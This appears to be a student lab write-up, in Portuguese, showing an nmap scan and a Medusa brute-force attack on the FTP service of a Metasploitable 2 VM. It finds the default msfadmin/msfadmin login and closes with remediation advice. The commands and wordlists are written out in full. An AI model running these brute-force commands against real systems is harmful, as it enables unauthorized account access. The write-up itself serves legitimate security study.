@@ -1,0 +1,99 @@
+=================================================
+PROJETO 1 - CYBERSECURITY
+Ataque de Brute Force com Medusa e Kali Linux
+=================================================
+
+Ambiente usado: Kali Linux como atacante e Metasploitable 2 como alvo
+(IP 192.168.56.102), os dois rodando em VMs no VirtualBox, na mesma
+rede host-only.
+
+---
+
+Antes de qualquer coisa, testei se a Kali conseguia se comunicar com
+a máquina alvo:
+
+ping -c 4 192.168.56.102
+
+Deu 0% de perda de pacotes, então a rede estava ok e eu podia seguir
+para a varredura.
+
+---
+
+Com a conexão confirmada, rodei o Nmap para ver o que estava aberto
+no alvo:
+
+nmap -n -sV -p 21-445 192.168.56.102
+
+Usei o -n para não tentar resolver DNS (nessa rede isolada isso só
+trava o scan), e o -sV para pegar a versão de cada serviço, não só
+se a porta estava aberta.
+
+O resultado trouxe várias portas abertas, entre elas:
+
+21/tcp  open  ftp         vsftpd 2.3.4
+22/tcp  open  ssh         OpenSSH 4.7p1 Debian 8ubuntu1
+139/tcp open  netbios-ssn Samba smbd 3.X - 4.X
+445/tcp open  netbios-ssn Samba smbd 3.X - 4.X
+
+Decidi focar na porta 21 (FTP) primeiro, já que o vsftpd 2.3.4 é uma
+versão bem antiga e é um alvo clássico pra esse tipo de teste.
+
+---
+
+Para o ataque de força bruta, precisava de duas listas: uma de
+usuários possíveis e outra de senhas possíveis. Criei os dois
+arquivos direto no terminal:
+
+echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+
+O -e ali é o que faz o \n virar quebra de linha de verdade dentro do
+arquivo, em vez de aparecer como texto literal.
+
+---
+
+Com as duas wordlists prontas, rodei o Medusa contra o serviço FTP:
+
+medusa -h 192.168.56.102 -U users.txt -P pass.txt -M ftp -t 6
+
+-h é o alvo, -U e -P são as wordlists de usuário e senha, -M diz qual
+serviço atacar (ftp) e -t 6 manda ele testar 6 combinações ao mesmo
+tempo pra ir mais rápido.
+
+Em poucos segundos ele achou uma combinação válida:
+
+ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS]
+
+Ou seja, de 16 combinações possíveis (4 usuários x 4 senhas), a
+msfadmin/msfadmin funcionou.
+
+---
+
+Para confirmar que não foi um falso positivo, testei manualmente:
+
+ftp 192.168.56.102
+
+Entrei com usuário msfadmin e a senha msfadmin, e realmente logou:
+
+220 (vsFTPd 2.3.4)
+Name (192.168.56.102:kali): msfadmin
+331 Please specify the password.
+Password:
+230 Login successful.
+
+(Antes disso eu tinha tentado com um usuário "kali" qualquer e senha
+errada só pra ver a reação do servidor, e ele recusou normalmente com
+"530 Login incorrect" - o que mostra que o serviço rejeita credenciais
+inválidas como esperado.)
+
+---
+
+O que isso mostra, na prática: o FTP do Metasploitable aceita uma
+credencial fraca e padrão (msfadmin/msfadmin), sem nenhum tipo de
+bloqueio depois de várias tentativas erradas. Num ambiente real, isso
+seria corrigido trocando a senha padrão, limitando tentativas de
+login, restringindo o acesso por IP/firewall e, idealmente, trocando
+o FTP por algo com criptografia, como SFTP.
+
+Teste feito em ambiente próprio e controlado (Kali + Metasploitable),
+só para fins de estudo.
